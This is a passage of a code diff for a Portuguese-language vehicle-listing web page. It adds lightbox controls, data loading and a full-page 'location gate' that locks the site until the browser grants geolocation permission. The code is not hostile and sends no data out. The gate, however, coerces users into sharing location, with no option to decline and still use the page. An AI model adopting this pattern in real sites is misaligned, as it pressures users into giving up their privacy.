+    function closeLightbox() { $('#lightbox').classList.remove('on'); $('#lightbox')._go = null; }
+    document.addEventListener('keydown', e => {
+      const lb = $('#lightbox');
+      if (e.key === 'Escape') { closeLightbox(); closeModal(); }
+      if (lb.classList.contains('on') && lb._go) { if (e.key === 'ArrowRight') lb._go(1); if (e.key === 'ArrowLeft') lb._go(-1); }
+    });
+    $('#lightbox').addEventListener('click', e => { if (e.target.classList.contains('lb-img') || e.target.id === 'lightbox') closeLightbox(); });
+
+
+    /* ---------- bloqueio por permissão de localização ----------
+       O modal #geoGate cobre a página (overlay com blur) e só some quando o
+       navegador informa permissão "granted" para geolocalização.
+       Para integrar a solicitação real, edite solicitarLocalizacao(). */
+    const geo = {
+      gate: document.getElementById('geoGate'),
+      msg: document.getElementById('geoMsg'),
+      btn: document.getElementById('geoBtn'),
+      inertEls: ['header.main', '#app', 'footer'],
+      position: null
+    };
+    function geoBloquear(on) {
+      geo.gate.classList.toggle('on', on);
+      document.documentElement.style.overflow = on ? 'hidden' : '';
+      geo.inertEls.forEach(sel => { const el = document.querySelector(sel); if (el) { on ? el.setAttribute('inert', '') : el.removeAttribute('inert'); } });
+      if (on) geo.btn.focus({ preventScroll: true });
+    }
+    function geoAplicar(state) {            // 'granted' | 'prompt' | 'denied'
+      const negado = state === 'denied';
+      geo.msg.classList.toggle('on', negado);
+      geo.msg.textContent = negado ? 'O acesso à localização está bloqueado neste navegador. Clique no cadeado ao lado do endereço, permita a localização para este site e recarregue a página.' : '';
+      geoBloquear(state !== 'granted');
+    }
+    /* ponto de integração: dispara o pedido de permissão do navegador */
+    function solicitarLocalizacao() {
+      if (!navigator.geolocation) return geoAplicar('denied');
+      navigator.geolocation.getCurrentPosition(
+        pos => { geo.position = pos.coords; geoAplicar('granted'); },
+        err => {
+          if (err.code === 1) return geoAplicar('denied');
+          if (geo.gate.classList.contains('on')) { geo.msg.textContent = 'Não foi possível obter sua localização agora. Verifique o GPS/conexão e tente novamente.'; geo.msg.classList.add('on'); }
+        },
+        { enableHighAccuracy: false, timeout: 15000, maximumAge: 600000 }
+      );
+    }
+    geo.btn.addEventListener('click', solicitarLocalizacao);
+    ['keydown'].forEach(ev => geo.gate.addEventListener(ev, e => { if (e.key === 'Escape') e.preventDefault(); }));
+    geoBloquear(true);                      // começa bloqueado até confirmar a permissão
+    if (navigator.permissions && navigator.permissions.query) {
+      navigator.permissions.query({ name: 'geolocation' }).then(st => {
+        geoAplicar(st.state);
+        st.onchange = () => geoAplicar(st.state);   // reage se o usuário mudar a permissão depois
+        if (st.state === 'granted') solicitarLocalizacao(); // apenas lê a posição, sem novo prompt
+      }).catch(() => geoAplicar('prompt'));
+    } else {
+      geoAplicar('prompt');                 // sem Permissions API: só libera após getCurrentPosition ok
+    }
+
+    /* ---------- init ---------- */
+    fetch(DATA_URL).then(r => r.json()).then(j => {
+      DB = j;
+      render(); addEventListener('hashchange', render);
+    }).catch(() => { app.innerHTML = '<div class="wrap"><div class="empty" style="margin:60px 0"><h2>Não foi possível carregar o banco de dados</h2><p style="margin-top:8px">Abra pelo servidor local (http://localhost) – <code>vehicles.json</code> precisa estar ao lado do index.html.</p></div></div>'; });
+  </script>
+</body>
+
+</html>
